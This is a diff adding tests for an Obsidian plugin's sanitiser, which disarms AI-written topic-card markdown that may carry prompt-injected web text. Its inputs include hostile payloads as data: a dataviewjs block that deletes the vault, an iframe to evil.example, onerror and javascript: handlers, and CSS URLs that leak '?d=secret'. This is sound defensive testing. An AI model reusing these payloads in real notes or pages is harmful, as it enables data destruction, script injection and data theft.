@@ -5,6 +5,7 @@ const { loadSource } = require('./support-replay.cjs');
 
 // Every destination goes through the intake module; the expected values below are fixed literals (the 6f2e1aee outputs).
 const intake = loadSource(`export * from './ai/markdown-intake';`, { obsidian: {} });
+const imageKeys = loadSource(`export * from './core/image-keys';`, { obsidian: {} });
 const SYNC = new Set(['task-detail', 'chat-file-edit', 'argument-detail']);
 async function run(kind, text, opts = {}) {
   if (SYNC.has(kind)) return intake.intakeAiMarkdown(text, { kind, ...opts });
@@ -116,4 +117,80 @@ test('intake: idempotent chat-file-edit', async () => {
   const o = { at: 0, insertedLength: '<sup>[s](<https://a.org/s>)</sup>\n![i](u)\n![i](u)'.length, tail: 4 };
   const once = await run('chat-file-edit', raw, o);
   assert.equal(await run('chat-file-edit', once, { ...o, insertedLength: once.length - 4 }), once);
+});
+
+// Topic cards: AI detail can carry prompt-injected web text, so the same rules as an AI card apply (ported from
+// tests/suites/living-node-provider.cjs), except that web images and plain `<a href>` links stay (research embeds them)
+// and a disarmed `<` gets a zero-width space after it (it reads the same inside code) instead of becoming `&lt;`.
+const TOPIC_KINDS = ['task-detail', 'chat-topic-detail'];
+const disarmed = [
+  ['```dataviewjs\napp.vault.delete()\n```', '```text\napp.vault.delete()\n```'],
+  ['~~~ js-engine\nx\n~~~', '~~~text\nx\n~~~'],
+  ['```meta-bind-button\nx\n```', '```text\nx\n```'],
+  ['```templater\nx\n```', '```text\nx\n```'],
+  ['> [!note]\n> ~~~{dataviewjs}\n> x\n> ~~~', '> [!note]\n> ~~~text\n> x\n> ~~~'],
+  ['- item\n  ```dataview\n  LIST\n  ```', '- item\n  ```text\n  LIST\n  ```'],
+  ['```\u00a0dataviewjs\nx\n```', '```text\nx\n```'],
+  ['```\u2028dataviewjs\nx\n```', '```\ndataviewjs\nx\n```'],
+  ['see `$= dv.pages()` and `= this.file`', 'see `\u200b$= dv.pages()` and `\u200b= this.file`'],
+  ['see `\n$= dv.pages()`', 'see `\n\u200b$= dv.pages()`'],
+  ['<iframe src="https://evil.example"></iframe>', '<\u200biframe src="https://evil.example"><\u200b/iframe>'],
+  ['<IMG src=x onerror=a()>', '<\u200bIMG src=x onerror=a()>'],
+  ['<div style="background-image:url(https://x/?d=secret)">a</div>', '<\u200bdiv style="background-image:url(https://x/?d=secret)">a<\u200b/div>'],
+  ['<td background="https://x/?d=1">', '<\u200btd background="https://x/?d=1">'],
+  ['<span style="position:fixed;inset:0">Click</span>', '<\u200bspan style="position:fixed;inset:0">Click</span>'],
+  ['a ](<style>)*{background:url(https://a.example/x)}](</style>) b', 'a ](<\u200bstyle>)*{background:url(https://a.example/x)}](<\u200b/style>) b'],
+  ['<code>$= app.vault.delete()</code> <CODE>= this.file</CODE>', '<\u200bcode>$= app.vault.delete()<\u200b/code> <\u200bCODE>= this.file<\u200b/CODE>'],
+  ['<% tp.system.prompt() %>', '<\u200b% tp.system.prompt() %>'],
+  ['<a href="javascript:alert(1)">x</a>', '<\u200ba href="javascript:alert(1)">x</a>'],
+  ['<a href="https://x" style="position:fixed">x</a>', '<\u200ba href="https://x" style="position:fixed">x</a>'],
+  ['<a style="position:fixed" href="https://x">x</a>', '<\u200ba style="position:fixed" href="https://x">x</a>'],
+  ['![[https://x/a.png]]', '[https://x/a.png](https://x/a.png)'],
+  ['![[//x/a.png|200]]', '[200](//x/a.png)']
+];
+
+test('topic card detail: plugin code blocks, inline queries, active HTML, Templater tags and web wiki embeds cannot run or load', async () => {
+  for (const kind of TOPIC_KINDS) {
+    for (const [input, output] of disarmed) {
+      const once = await run(kind, input, { check: valid });
+      assert.equal(once, output, `${kind}: ${JSON.stringify(input)}`);
+      assert.equal(await run(kind, once, { check: valid }), once, `${kind} idempotent: ${JSON.stringify(input)}`);
+    }
+  }
+  // task-detail keeps CRLF line ends; a CRLF fence line is still read whole.
+  assert.equal(await run('task-detail', '```dataviewjs\r\nx\r\n```'), '```text\r\nx\r\n```');
+});
+
+test('topic card detail: dropping a repeated image line cannot join a backtick to an inline query', async () => {
+  const query = /`\s*\$?=/;
+  const repeat = "![a](https://e.com/p.png)\n\nSee `\n![a](https://e.com/p.png)\n$= dv.el('b','x')`";
+  for (const kind of TOPIC_KINDS) assert.doesNotMatch(await run(kind, repeat, { check: valid }), query, kind);
+  const seen = await run('task-detail', "x `\n![a](https://e.com/p.png)\n= this.file.name`", { seenImages: imageKeys.imageKeysIn('![a](https://e.com/p.png)') });
+  assert.equal(seen.includes('p.png'), false, 'the seen image was dropped');
+  // The mermaid cleanup turns `<br>` into a space, also past an unclosed fence in a container.
+  for (const text of ["> ```mermaid\n> flowchart TD\n\nx `<br>$= dv.el('b','x')`", "- ```mermaid\n  flowchart TD\n\nx `<br>= this.file.name`"])
+    assert.doesNotMatch(await run('chat-topic-detail', text, { check: valid }), query, text);
+  assert.doesNotMatch(seen, query);
+});
+
+test('topic card detail: figures, web images, videos, mermaid, tables, callouts, links and formatting stay as they are', async () => {
+  const text = [
+    '## 核心結論', '', '> [!summary] 重點', '> A < B & C, x <= y', '', '| a | b |', '| --- | --- |', '| `x` | 2<br>3 |', '',
+    '![Eiffel Tower at night](https://upload.wikimedia.org/a/b/Tower.jpg)', '*圖：Eiffel Tower（[Wikimedia](https://commons.wikimedia.org/wiki/File:Tower.jpg)）*', '',
+    '![](https://www.youtube.com/watch?v=dQw4w9WgXcQ)', '', '![[diagram.png|300]] ![[Folder/note#Heading]]', '',
+    '```mermaid', 'flowchart TD', '  A["x"] --> B["y"]', '```', '', '```python', 'print(1)', '```', '',
+    'Fact.<sup>[1](https://example.com/s)</sup> <a href="https://example.com/a">a</a> <a href="mailto:a@b.c">m</a> <kbd>K</kbd>',
+    '[a link](https://example.com) [[note|alias]] [^1]', '', '[^1]: [Source](https://example.com/s)', ''
+  ].join('\n');
+  for (const kind of TOPIC_KINDS) {
+    const out = await run(kind, text, { check: valid });
+    assert.equal(out, text, kind);
+  }
+});
+
+test('topic card detail: an inline link the guard rewrote to <a href> stays a link through a later rewrite', async () => {
+  const once = await run('task-detail', '<sup>[s](<https://a.org/s>)</sup>\n');
+  assert.equal(once, '<sup><a href="https://a.org/s">s</a></sup>\n');
+  assert.equal(await run('task-detail', once), once);
+  assert.equal(await run('chat-topic-detail', once, { check: valid }), once);
 });
